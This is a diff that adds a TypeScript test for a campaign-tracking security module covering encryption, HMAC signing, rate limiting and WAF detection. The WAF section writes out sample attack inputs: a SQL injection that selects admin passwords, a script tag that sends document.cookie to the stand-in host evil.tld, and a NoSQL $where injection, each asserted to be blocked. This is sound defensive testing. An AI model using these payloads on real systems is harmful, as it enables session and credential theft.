+});
+
+test('security-shield enforces AES-256-GCM authenticated encryption, HMAC-SHA256 click/postback signing, SQLi/XSS/NoSQLi WAF blocking, anti-DDoS rate limiting, and anti-fake-conversion protection', async () => {
+  const {
+    encryptPayloadAes256Gcm,
+    decryptPayloadAes256Gcm,
+    signClickAttributionToken,
+    verifyClickAttributionToken,
+    computePostbackHmacSignature,
+    verifyPostbackHmacSignature,
+    inspectPayloadForMaliciousPatterns,
+    evaluateRateLimitAndDdosShield,
+    resetRateLimiterForTests,
+    validateConversionIntegrityAgainstFakeEvents,
+  } = await import('./security-shield.ts');
+
+  // 1. AES-256-GCM authenticated encryption & tamper rejection
+  const secretMessage = JSON.stringify({
+    campaignId: 'CMP-8492',
+    txId: 'TX-9001',
+    payoutInr: 1450,
+  });
+  const ciphertext = encryptPayloadAes256Gcm(secretMessage);
+  assert.equal(ciphertext.startsWith('v1.'), true);
+  assert.equal(decryptPayloadAes256Gcm(ciphertext), secretMessage);
+
+  // Tampering with ciphertext must fail GCM tag verification and return null
+  const tampered = `${ciphertext.slice(0, -4)}XXXX`;
+  assert.equal(decryptPayloadAes256Gcm(tampered), null);
+
+  // 2. Cryptographic click attribution token signing & verification
+  const signedClick = signClickAttributionToken('CMP-8492', 1730000000000);
+  assert.equal(signedClick.startsWith('cx_clk_'), true);
+  assert.equal(verifyClickAttributionToken(signedClick, 'CMP-8492'), true);
+  assert.equal(verifyClickAttributionToken(signedClick, 'CMP-9999'), false);
+  assert.equal(verifyClickAttributionToken('cx_clk_forged_token', 'CMP-8492'), false);
+
+  // 3. S2S Postback HMAC-SHA256 signature verification
+  const sig = computePostbackHmacSignature({
+    clickId: signedClick,
+    campaignId: 'CMP-8492',
+    offerId: 'OFR-8492',
+    event: 'kyc_approved',
+    txId: 'TX-9910',
+    status: 'approved',
+  });
+  assert.equal(sig.length, 64);
+  assert.equal(
+    verifyPostbackHmacSignature(
+      {
+        clickId: signedClick,
+        campaignId: 'CMP-8492',
+        offerId: 'OFR-8492',
+        event: 'kyc_approved',
+        txId: 'TX-9910',
+        status: 'approved',
+      },
+      sig
+    ),
+    true
+  );
+  assert.equal(
+    verifyPostbackHmacSignature(
+      {
+        clickId: signedClick,
+        campaignId: 'CMP-8492',
+        offerId: 'OFR-8492',
+        event: 'fake_inflated_event',
+        txId: 'TX-9910',
+        status: 'approved',
+      },
+      sig
+    ),
+    false
+  );
+
+  // 4. Deep SQL Injection, XSS, NoSQLi & Jammer WAF inspection
+  const sqliCheck = inspectPayloadForMaliciousPatterns({
+    clickId: "cx_123' UNION SELECT password FROM admin_profiles --",
+  });
+  assert.equal(sqliCheck.safe, false);
+  assert.equal(sqliCheck.threatCategory, 'sqli');
+
+  const xssCheck = inspectPayloadForMaliciousPatterns({
+    userName: '<script>fetch("https://evil.tld?c="+document.cookie)</script>',
+  });
+  assert.equal(xssCheck.safe, false);
+  assert.equal(xssCheck.threatCategory, 'xss');
+
+  const protoCheck = inspectPayloadForMaliciousPatterns({
+    filter: { $where: 'this.password.length > 0' },
+  });
+  assert.equal(protoCheck.safe, false);
+  assert.equal(protoCheck.threatCategory, 'nosqli_proto');
+
+  // 5. Anti-Fake Event & Anti-Fake Conversion guard
+  const sampleCamp = {
+    id: 'CMP-8492',
+    offerId: 'OFR-8492',
+    conversionEvents: [
+      { id: 'EVT-1', name: 'KYC Approved', identifier: 'kyc_approved', payoutInr: 1200 },
+    ],
+  } as unknown as import('./crosx-logic').CampaignRecord;
+
+  const fakeEventCheck = validateConversionIntegrityAgainstFakeEvents({
+    mode: 'production',
+    protocol: 'S2S',
+    clickId: signedClick,
+    campaignId: 'CMP-8492',
+    offerId: 'OFR-8492',
+    event: 'fake_scripter_event_999',
+    txId: 'TX-FAKE-01',
+    targetCampaign: sampleCamp,
+  });
+  assert.equal(fakeEventCheck.valid, false);
+  assert.equal(fakeEventCheck.threatType, 'fake_event_blocked');
+
+  // 6. Sliding-Window Rate Limiter & Anti-DDoS Quarantine
+  resetRateLimiterForTests();
+  for (let i = 0; i < 15; i++) {
+    const rl = evaluateRateLimitAndDdosShield('203.0.113.99', 'auth_login', 1000 + i);
+    assert.equal(rl.allowed, true);
+  }
+  const blocked16th = evaluateRateLimitAndDdosShield('203.0.113.99', 'auth_login', 2000);
+  assert.equal(blocked16th.allowed, false);
+});
